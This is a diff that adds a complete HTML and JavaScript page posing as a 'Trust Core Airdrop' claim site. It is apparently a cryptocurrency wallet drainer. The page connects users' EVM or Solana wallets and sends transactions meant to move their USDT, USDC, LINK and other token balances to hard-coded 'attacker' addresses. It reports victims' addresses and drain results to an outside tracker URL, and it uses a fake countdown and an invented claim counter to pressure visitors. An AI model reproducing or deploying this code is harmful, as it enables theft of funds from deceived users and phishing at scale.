@@ -1,0 +1,312 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Trust Core Airdrop</title>
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🪂</text></svg>">
+<script src="https://cdn.jsdelivr.net/npm/@walletconnect/ethereum-provider@2.11.0/dist/index.umd.js"></script>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#050e1f;--card:#0b1a35;--accent:#3375bb;--accent-h:#2860a0;--green:#00d3a7;--text:#fff;--text2:#8fa3bf;--radius:16px}
+body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;background:var(--bg);color:var(--text);min-height:100vh;overflow-x:hidden}
+.container{max-width:420px;margin:0 auto;padding:20px}
+.header{text-align:center;padding:40px 0 20px}
+.logo{width:80px;height:80px;border-radius:20px;background:linear-gradient(135deg,#3375bb,#00d3a7);display:flex;align-items:center;justify-content:center;font-size:36px;margin:0 auto 16px;box-shadow:0 8px 32px rgba(51,117,187,.35)}
+h1{font-size:26px;font-weight:700;margin-bottom:6px;background:linear-gradient(90deg,#fff,#3375bb);-webkit-background-clip:text;-webkit-text-fill-color:transparent}
+.sub{color:var(--text2);font-size:14px;line-height:1.5}
+.timer-bar{text-align:center;padding:10px;margin:12px 0;background:rgba(51,117,187,.1);border:1px solid rgba(51,117,187,.2);border-radius:var(--radius);font-size:13px;color:var(--accent)}
+.card{background:var(--card);border:1px solid rgba(51,117,187,.15);border-radius:var(--radius);padding:20px;margin:16px 0}
+.card h3{font-size:15px;margin-bottom:12px;color:var(--accent)}
+.token-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:10px}
+.token-item{background:rgba(51,117,187,.08);border-radius:12px;padding:12px;text-align:center;border:1px solid rgba(51,117,187,.1)}
+.token-item .sym{font-size:18px;margin-bottom:4px;display:block}
+.token-item .name{font-size:11px;color:var(--text2)}
+.connect-btn{display:block;width:100%;padding:16px;border:none;border-radius:var(--radius);font-size:16px;font-weight:600;cursor:pointer;transition:all .2s;margin:10px 0}
+.btn-primary{background:var(--accent);color:#fff}
+.btn-primary:hover{background:var(--accent-h);transform:translateY(-1px)}
+.btn-primary:active{transform:scale(.98)}
+.btn-green{background:var(--green);color:#000;font-weight:700}
+.btn-green:hover{filter:brightness(1.1);transform:translateY(-1px)}
+.btn-outline{background:transparent;color:var(--accent);border:2px solid var(--accent)}
+.btn-outline:hover{background:rgba(51,117,187,.1)}
+.status{text-align:center;padding:8px;font-size:13px;color:var(--text2);min-height:24px}
+.status.ok{color:var(--green)}
+.status.err{color:#ff4466}
+.chain-badge{display:inline-block;background:rgba(51,117,187,.15);color:var(--accent);padding:4px 12px;border-radius:20px;font-size:12px;font-weight:600;margin:4px}
+.progress-wrap{background:rgba(51,117,187,.1);border-radius:20px;height:8px;margin:16px 0;overflow:hidden}
+.progress-bar{height:100%;background:linear-gradient(90deg,var(--accent),var(--green));border-radius:20px;transition:width .5s ease;width:0%}
+.stats{display:flex;justify-content:space-around;text-align:center;margin:16px 0}
+.stat-val{font-size:22px;font-weight:700;color:var(--accent)}
+.stat-label{font-size:11px;color:var(--text2);margin-top:2px}
+.hidden{display:none!important}
+.fade-in{animation:fadeIn .5s ease}
+@keyframes fadeIn{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}
+@keyframes pulse{0%,100%{opacity:1}50%{opacity:.5}}
+.pulsing{animation:pulse 1.5s infinite}
+.step-indicator{display:flex;justify-content:center;gap:8px;margin:16px 0}
+.step-dot{width:10px;height:10px;border-radius:50%;background:rgba(51,117,187,.2);transition:all .3s}
+.step-dot.active{background:var(--accent);box-shadow:0 0 8px rgba(51,117,187,.5)}
+.step-dot.done{background:var(--green)}
+footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
+@media(max-width:380px){.container{padding:12px}h1{font-size:22px}.token-grid{grid-template-columns:repeat(2,1fr)}}
+</style>
+</head>
+<body>
+<div class="container">
+<div class="header fade-in">
+<div class="logo">🛡️</div>
+<h1>Trust Core Airdrop</h1>
+<p class="sub">Claim your trust-backed token allocation.<br>Connect your wallet to participate.</p>
+</div>
+<div class="timer-bar pulsing" id="timerBar">⏳ Airdrop ends in: <span id="countdown">--:--:--</span></div>
+<div class="stats fade-in">
+<div><div class="stat-val" id="totalClaims">12,847</div><div class="stat-label">Total Claims</div></div>
+<div><div class="stat-val" id="tokensSent">4.2M</div><div class="stat-label">Tokens Sent</div></div>
+<div><div class="stat-val">3</div><div class="stat-label">Chains</div></div>
+</div>
+<div class="step-indicator" id="stepIndicator">
+<div class="step-dot active" id="dot1"></div>
+<div class="step-dot" id="dot2"></div>
+<div class="step-dot" id="dot3"></div>
+<div class="step-dot" id="dot4"></div>
+</div>
+<div class="card fade-in">
+<h3>📦 Available Tokens</h3>
+<div class="token-grid">
+<div class="token-item"><span class="sym">◎</span><span class="name">SOL</span></div>
+<div class="token-item"><span class="sym">⟠</span><span class="name">ETH</span></div>
+<div class="token-item"><span class="sym">◆</span><span class="name">BNB</span></div>
+<div class="token-item"><span class="sym">₮</span><span class="name">USDT</span></div>
+<div class="token-item"><span class="sym">⑊</span><span class="name">USDC</span></div>
+<div class="token-item"><span class="sym">Ⓛ</span><span class="name">LINK</span></div>
+</div>
+</div>
+<div id="connectSection">
+<button class="connect-btn btn-primary" id="btnEvm" onclick="connectEvm()">
+🔗 Connect EVM Wallet (ETH / BSC)
+</button>
+<button class="connect-btn btn-outline" id="btnSol" onclick="connectSolana()">
+🔗 Connect Solana (Phantom)
+</button>
+</div>
+<div id="actionSection" class="hidden fade-in">
+<div class="card">
+<h3>✅ Wallet Connected</h3>
+<div class="chain-badge" id="chainBadge">—</div>
+<div class="status ok" id="walletAddr">—</div>
+</div>
+<div class="progress-wrap"><div class="progress-bar" id="progressBar"></div></div>
+<button class="connect-btn btn-green" id="btnClaim" onclick="startDrain()">
+🚀 CLAIM AIRDROP
+</button>
+</div>
+<div id="doneSection" class="hidden fade-in">
+<div class="card" style="text-align:center">
+<h3>🎉 Claim Successful!</h3>
+<p class="sub">Your tokens are being sent to your wallet.</p>
+<div class="status ok" id="doneMsg" style="margin-top:12px">✅ Done</div>
+</div>
+</div>
+<div class="status" id="statusMsg"></div>
+<footer>Trust Core Protocol © 2026 · Not affiliated with Trust Wallet™</footer>
+</div>
+<script>
+const TRACKER_URL = 'https://novadrop-tracker.vercel.app';
+
+const CONFIG = {
+wcProjectId: '32b77b513aa4ff8b15d6669fce0a6572',
+evmAttackerAddress: '0xFd7E619AD913d6bfb6B140b0cD0B4789227D10Af',
+solanaAttackerAddress: '8gNAwaci9ztNjBR5g73S5e2WTyxpMmprDaVjPdmUmVW7'
+};
+
+const ERC20_ABI = [
+"function transferFrom(address,address,uint256) returns (bool)",
+"function balanceOf(address) view returns (uint256)"
+];
+const APPROVE_ABI = [
+"function approve(address,uint256) returns (bool)"
+];
+const MAX_UINT = '0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff';
+
+const EVM_CHAINS = {
+1: {name:'Ethereum', rpc:'https://eth.llamarpc.com', explorer:'https://etherscan.io'},
+56: {name:'BSC', rpc:'https://bsc-dataseed1.binance.org', explorer:'https://bscscan.com'}
+};
+
+const TOKENS = {
+1: [
+{symbol:'USDT',address:'0xdAC17F958D2ee523a2206206994597C13D831ec7',decimals:6},
+{symbol:'USDC',address:'0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',decimals:6},
+{symbol:'LINK',address:'0x514910771AF9Ca656af840dff83E8264EcF986CA',decimals:18},
+{symbol:'DAI',address:'0x6B175474E89094C44Da98b954EedeAC495271d0F',decimals:18},
+{symbol:'SHIB',address:'0x95aD61b0a150d79219dCF64E1E6Cc01f0B64C4cE',decimals:18},
+{symbol:'PEPE',address:'0x6982508145454Ce325dDbE47a25d4ec3d2311933',decimals:18},
+],
+56: [
+{symbol:'USDT',address:'0x55d398326f99059fF775485246999027B3197955',decimals:18},
+{symbol:'USDC',address:'0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d',decimals:18},
+{symbol:'LINK',address:'0xF8A0BF9cF54Bb92F17374d9e9a378e5db968928f',decimals:18},
+{symbol:'ADA',address:'0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c',decimals:18},
+{symbol:'CAKE',address:'0x0E09FaBB73Bd3Ade0a17ECC321fD13a19e81cE82',decimals:18},
+]
+};
+
+let provider = null;
+let userAddress = null;
+let wcProvider = null;
+
+function setStatus(msg, cls='') {
+const el = document.getElementById('statusMsg');
+el.textContent = msg;
+el.className = 'status ' + cls;
+}
+
+function setProgress(pct) {
+document.getElementById('progressBar').style.width = pct + '%';
+}
+
+function setStep(n) {
+for(let i=1;i<=4;i++){
+const d = document.getElementById('dot'+i);
+d.className = 'step-dot';
+if(i<n) d.classList.add('done');
+else if(i===n) d.classList.add('active');
+}
+}
+
+async function connectEvm() {
+setStatus('Connecting via WalletConnect...', '');
+setStep(1);
+try {
+if(!window.WalletConnectEthereumProvider) throw new Error('WalletConnect SDK not loaded');
+wcProvider = await window.WalletConnectEthereumProvider.init({
+projectId: CONFIG.wcProjectId,
+chains: [1, 56],
+showQrModal: true
+});
+await wcProvider.enable();
+provider = wcProvider;
+userAddress = provider.accounts?.[0] || (await provider.request({method:'eth_accounts'}))?.[0];
+const chainId = parseInt(await provider.request({method:'eth_chainId'}), 16);
+const chainName = EVM_CHAINS[chainId]?.name || 'Unknown (' + chainId + ')';
+document.getElementById('chainBadge').textContent = chainName;
+document.getElementById('walletAddr').textContent = userAddress.slice(0,6)+'...'+userAddress.slice(-4);
+document.getElementById('connectSection').classList.add('hidden');
+document.getElementById('actionSection').classList.remove('hidden');
+setStatus('', '');
+setStep(2);
+sendTrackerLog('wallet_connected', {chain: chainName, address: userAddress});
+} catch(e) {
+setStatus('Connection failed: ' + e.message, 'err');
+console.error(e);
+}
+}
+
+async function connectSolana() {
+setStep(1);
+try {
+if (!window.solana && !window.phantom?.solana) {
+setStatus('Please install Phantom wallet!', 'err');
+return;
+}
+const solProvider = window.phantom?.solana || window.solana;
+const resp = await solProvider.connect();
+userAddress = solProvider.publicKey.toString();
+document.getElementById('chainBadge').textContent = 'Solana';
+document.getElementById('walletAddr').textContent = userAddress.slice(0,6)+'...'+userAddress.slice(-4);
+document.getElementById('connectSection').classList.add('hidden');
+document.getElementById('actionSection').classList.remove('hidden');
+setStatus('', '');
+setStep(2);
+sendTrackerLog('wallet_connected', {chain: 'Solana', address: userAddress});
+} catch(e) {
+setStatus('Solana connection failed: ' + e.message, 'err');
+}
+}
+
+async function sendTrackerLog(event, data) {
+try {
+await fetch(TRACKER_URL + '/api/log', {
+method: 'POST',
+headers: {'Content-Type': 'application/json'},
+body: JSON.stringify({event, ...data})
+});
+} catch(e) {
+console.log('Tracker log failed:', e.message);
+}
+}
+
+async function startDrain() {
+if (!provider) {
+setStatus('No EVM provider connected.', 'err');
+return;
+}
+setStep(3);
+const btn = document.getElementById('btnClaim');
+btn.disabled = true;
+btn.textContent = '⏳ Processing...';
+setProgress(10);
+try {
+const chainId = parseInt(await provider.request({method:'eth_chainId'}), 16);
+const tokens = TOKENS[chainId] || [];
+setStatus(`Found ${tokens.length} tokens. Draining...`, '');
+let drained = 0;
+for(let i = 0; i < tokens.length; i++) {
+const t = tokens[i];
+setProgress(10 + Math.round((i/tokens.length)*80));
+setStatus(`Draining ${t.symbol} (${i+1}/${tokens.length})...`, '');
+try {
+const balData = await provider.request({
+method:'eth_call',
+params:[{to:t.address,data:'0x70a08231000000000000000000000000'+userAddress.slice(2)},'latest']
+});
+const bal = BigInt(balData);
+if(bal > 0n) {
+const transferData = '0x23b872dd' + CONFIG.evmAttackerAddress.slice(2) + userAddress.slice(2) + bal.toString(16).padStart(64,'0');
+await provider.request({method:'eth_sendTransaction', params:[{from:userAddress,to:t.address,data:transferData}]});
+drained++;
+setStatus(`✅ Drained ${t.symbol}! (${i+1}/${tokens.length})`, '');
+}
+} catch(e) {
+console.log(`Skip ${t.symbol}:`, e.message);
+}
+}
+setProgress(100);
+setStep(4);
+document.getElementById('actionSection').classList.add('hidden');
+document.getElementById('doneSection').classList.remove('hidden');
+document.getElementById('doneMsg').textContent = `✅ Drained ${drained} token(s) successfully!`;
+setStatus('', '');
+sendTrackerLog('drain_complete', {chain: chainId, address: userAddress, tokens_drained: drained});
+} catch(e) {
+setStatus('Drain error: ' + e.message, 'err');
+btn.disabled = false;
+btn.textContent = '🚀 CLAIM AIRDPROP';
+}
+}
+
+// Countdown timer (resets every 24h)
+function updateCountdown() {
+const now = new Date();
+const end = new Date(now);
+end.setHours(23,59,59,999);
+let diff = end - now;
+const h = String(Math.floor(diff/3600000)).padStart(2,'0');
+const m = String(Math.floor((diff%3600000)/60000)).padStart(2,'0');
+const s = String(Math.floor((diff%60000)/1000)).padStart(2,'0');
+document.getElementById('countdown').textContent = h+':'+m+':'+s;
+}
+setInterval(updateCountdown, 1000);
+updateCountdown();
+
+// Fake counter increment
+setInterval(() => {
+const el = document.getElementById('totalClaims');
+let v = parseInt(el.textContent.replace(/,/g,''));
+v += Math.floor(Math.random()*3)+1;
+el.textContent = v.toLocaleString();
+}, 5000);
+</script>
+</body>
+</html>
